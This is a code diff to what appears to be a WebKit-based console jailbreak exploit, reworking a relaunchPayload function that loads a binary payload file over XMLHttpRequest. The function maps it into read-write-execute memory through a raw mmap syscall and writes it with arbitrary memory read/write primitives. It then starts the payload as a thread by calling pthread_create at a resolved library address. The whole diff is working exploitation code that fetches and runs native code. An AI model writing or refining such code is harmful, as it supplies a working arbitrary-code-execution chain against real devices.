@@ -926,63 +926,73 @@ let allDone = false,
       const a = new int64(r.lo, r.hi);
       return a.hi === 0 && a.low === 0 ? -1 : p.read4(a) | 0;
     }
-    async function relaunchPayload() {
-      let blob = null;
-      try {
-        const r = await fetch(PAYLOAD_FILE);
-        if (r.ok) blob = new Uint8Array(await r.arrayBuffer());
-      } catch (e) {}
-      if (!blob || blob[0] !== 0xe9) {
-        mark("JB-RELAUNCH", "file=" + PAYLOAD_FILE + " blob=unusable");
-        return;
-      }
-      const sz = (blob.length + 0x3fff) & ~0x3fff;
-      const m = sc(SYS.mmap, 0, sz, 7, 0x1002, -1, 0);
-      const entry = new int64(m.lo, m.hi);
-      if (m.i32 === -1 || entry.hi >>> 0 === 0) {
-        mark("JB-RELAUNCH", "mmap failed err=" + errno());
-        return;
-      }
-      for (let o = 0; o < blob.length; o += 8) {
-        let lo = 0,
-          hi = 0;
-        for (let k = 0; k < 4; k++) lo |= (blob[o + k] || 0) << (8 * k);
-        for (let k = 0; k < 4; k++) hi |= (blob[o + 4 + k] || 0) << (8 * k);
-        p.write8(entry.add32(o), new int64(lo >>> 0, hi >>> 0));
-      }
-      let bad = -1;
-      for (let o = 0; o < blob.length && bad < 0; o++)
-        if (p.read1(entry.add32(o)) !== blob[o]) bad = o;
-      if (bad >= 0) {
-        mark("JB-RELAUNCH", "copy MISMATCH@0x" + bad.toString(16));
-        return;
-      }
-      const fn = p.read8(webkitBase.add32(off.wk___imp_pthread_create));
-      const expect = libkernelBase.add32(off.k_pthread_create);
-      if (fn.low !== expect.low || fn.hi !== expect.hi) {
-        mark("JB-RELAUNCH", "pthread_create got=" + fn + " want=" + expect);
-        return;
-      }
-      const thr = new ArrayBuffer(8);
-      keepAlive.push(thr);
-      new Uint8Array(thr).fill(0);
-      const rc = callAddr(expect, [bufAddr(thr), 0, entry, 0]).i32;
-      const tdv = new DataView(thr);
-      const handle = new int64(tdv.getUint32(0, true), tdv.getUint32(4, true));
-      payloadRunning = rc === 0 && handle.hi >>> 0 > 0;
-      check(
-        "JB-RELAUNCH",
-        payloadRunning,
-        "file=" +
-          PAYLOAD_FILE +
-          " bytes=" +
-          blob.length +
-          " pthread_create=" +
-          rc +
-          " handle=" +
-          handle,
-      );
+    /* REPLACE THE relaunchPayload FUNCTION WITH THIS: */
+async function relaunchPayload() {
+  let blob = null;
+  try {
+    const xhr = new XMLHttpRequest();
+    xhr.open('GET', PAYLOAD_FILE + '?nocache=' + Date.now(), false); // synchronous for simplicity in this context
+    xhr.responseType = 'arraybuffer';
+    xhr.send(null);
+    
+    if (xhr.status === 200 || xhr.status === 0) {
+      blob = new Uint8Array(xhr.response);
     }
+  } catch (e) {
+    mark("JB-RELAUNCH", "fetch error: " + (e && e.message));
+  }
+  
+  if (!blob || blob.length === 0 || blob[0] !== 0xe9) {
+    mark("JB-RELAUNCH", "file=" + PAYLOAD_FILE + " blob=unusable or missing");
+    return;
+  }
+  
+  const sz = (blob.length + 0x3fff) & ~0x3fff;
+  const m = sc(SYS.mmap, 0, sz, 7, 0x1002, -1, 0);
+  const entry = new int64(m.lo, m.hi);
+  if (m.i32 === -1 || entry.hi >>> 0 === 0) {
+    mark("JB-RELAUNCH", "mmap failed err=" + errno());
+    return;
+  }
+  
+  for (let o = 0; o < blob.length; o += 8) {
+    let lo = 0, hi = 0;
+    for (let k = 0; k < 4; k++) lo |= (blob[o + k] || 0) << (8 * k);
+    for (let k = 0; k < 4; k++) hi |= (blob[o + 4 + k] || 0) << (8 * k);
+    p.write8(entry.add32(o), new int64(lo >>> 0, hi >>> 0));
+  }
+  
+  let bad = -1;
+  for (let o = 0; o < blob.length && bad < 0; o++) {
+    if (p.read1(entry.add32(o)) !== blob[o]) bad = o;
+  }
+  
+  if (bad >= 0) {
+    mark("JB-RELAUNCH", "copy MISMATCH@0x" + bad.toString(16));
+    return;
+  }
+  
+  const fn = p.read8(webkitBase.add32(off.wk___imp_pthread_create));
+  const expect = libkernelBase.add32(off.k_pthread_create);
+  if (fn.low !== expect.low || fn.hi !== expect.hi) {
+    mark("JB-RELAUNCH", "pthread_create got=" + fn + " want=" + expect);
+    return;
+  }
+  
+  const thr = new ArrayBuffer(8);
+  keepAlive.push(thr);
+  new Uint8Array(thr).fill(0);
+  const rc = callAddr(expect, [bufAddr(thr), 0, entry, 0]).i32;
+  const tdv = new DataView(thr);
+  const handle = new int64(tdv.getUint32(0, true), tdv.getUint32(4, true));
+  payloadRunning = rc === 0 && handle.hi >>> 0 > 0;
+  
+  check(
+    "JB-RELAUNCH",
+    payloadRunning,
+    "file=" + PAYLOAD_FILE + " bytes=" + blob.length + " pthread_create=" + rc + " handle=" + handle,
+  );
+}
 
     if (params.get("afterglow")) {
       
